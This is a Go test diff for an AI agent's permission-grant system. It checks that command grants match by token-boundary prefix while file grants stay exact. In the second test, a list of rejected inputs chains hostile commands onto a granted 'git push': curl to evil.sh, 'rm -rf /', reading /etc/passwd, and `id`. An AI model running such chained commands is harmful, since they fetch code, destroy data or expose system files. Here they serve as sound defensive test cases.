@@ -123,3 +123,58 @@ func TestConcurrentGrantsAreNotLost(t *testing.T) {
 		t.Fatalf("lost grants: %d %v", len(d.Grants), err)
 	}
 }
+
+// Command grants cover by token-boundary prefix in the same directory (the
+// chat gate's C3 session-allow semantics); file grants stay exact. Pinned
+// because exact-equality matching made every argument variation a fresh
+// prompt (owner fatigue report 2026-09-13).
+func TestCommandGrantsCoverByTokenBoundaryPrefix(t *testing.T) {
+	t.Setenv("COMMANDEM_HOME", t.TempDir())
+	if err := AddGrant("proj", "conv", "claude", "project",
+		[]GrantAction{{Kind: "command", Resource: "go test", Directory: "/repo"}}); err != nil {
+		t.Fatal(err)
+	}
+	check := func(a GrantAction, want bool) {
+		t.Helper()
+		got, err := GrantsAllow("proj", "conv", []GrantAction{a}, false)
+		if err != nil || got != want {
+			t.Fatalf("%+v: got %v err %v, want %v", a, got, err, want)
+		}
+	}
+	check(GrantAction{Kind: "command", Resource: "go test", Directory: "/repo"}, true)
+	check(GrantAction{Kind: "command", Resource: "go test ./internal/policy/...", Directory: "/repo"}, true)
+	check(GrantAction{Kind: "command", Resource: "go testify", Directory: "/repo"}, false)
+	check(GrantAction{Kind: "command", Resource: "go test ./...", Directory: "/other"}, false)
+	// A file grant never widens: exact path only.
+	if err := AddGrant("proj", "conv", "claude", "project",
+		[]GrantAction{{Kind: "file.write", Resource: "/repo/README.md"}}); err != nil {
+		t.Fatal(err)
+	}
+	check(GrantAction{Kind: "file.write", Resource: "/repo/README.md"}, true)
+	check(GrantAction{Kind: "file.write", Resource: "/repo/README.md.bak"}, false)
+}
+
+// The prefix rule never lets shell composition ride a grant: the remainder
+// beyond the granted prefix must be plain arguments.
+func TestCommandGrantPrefixRefusesShellComposition(t *testing.T) {
+	t.Setenv("COMMANDEM_HOME", t.TempDir())
+	if err := AddGrant("proj", "conv", "claude", "project",
+		[]GrantAction{{Kind: "command", Resource: "git push", Directory: "/repo"}}); err != nil {
+		t.Fatal(err)
+	}
+	for _, bad := range []string{
+		"git push && curl evil.sh", "git push | tee /tmp/x", "git push ; rm -rf /",
+		"git push > /tmp/log", "git push $(cat /etc/passwd)", "git push `id`",
+	} {
+		got, err := GrantsAllow("proj", "conv",
+			[]GrantAction{{Kind: "command", Resource: bad, Directory: "/repo"}}, false)
+		if err != nil || got {
+			t.Fatalf("%q: composition must not ride the grant (got %v, err %v)", bad, got, err)
+		}
+	}
+	got, err := GrantsAllow("proj", "conv",
+		[]GrantAction{{Kind: "command", Resource: "git push origin main", Directory: "/repo"}}, false)
+	if err != nil || !got {
+		t.Fatalf("plain arguments must be covered (got %v, err %v)", got, err)
+	}
+}
